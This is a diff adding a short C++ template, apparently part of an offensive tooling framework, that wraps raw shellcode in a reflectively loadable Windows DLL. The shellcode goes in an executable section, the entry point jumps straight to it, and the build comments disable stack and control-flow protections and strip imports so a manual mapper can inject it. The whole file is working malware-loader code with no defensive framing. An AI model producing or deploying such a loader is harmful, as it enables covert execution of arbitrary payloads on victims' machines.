@@ -1,0 +1,23 @@
+// Reflective Payload DLL — minimal PE wrapper for SLOT_4_05.
+// Embeds the raw position-independent shellcode in a dedicated executable
+// section (.sc) and jumps to it from the entry point. Compiled with
+// /LD /NODEFAULTLIB /GS- /guard:cf- /ENTRY:ReflectiveEntry so the resulting
+// DLL has ZERO imports — the manual mapper in slot4_reflective_dll skips
+// import resolution entirely and only applies base relocations + sections.
+//
+// Jinja vars: payload_array — C array initializer of the raw shellcode bytes.
+
+#include <windows.h>
+
+#pragma section(".sc", read, execute)
+__declspec(allocate(".sc")) static const unsigned char g_payload[] = {
+{{ payload_array }}
+};
+
+typedef void (*pfn_payload)(void);
+
+extern "C" BOOL WINAPI ReflectiveEntry(HINSTANCE hinstDLL, DWORD reason, LPVOID reserved) {
+    (void)hinstDLL; (void)reason; (void)reserved;
+    ((pfn_payload)(void*)g_payload)();
+    return TRUE;
+}
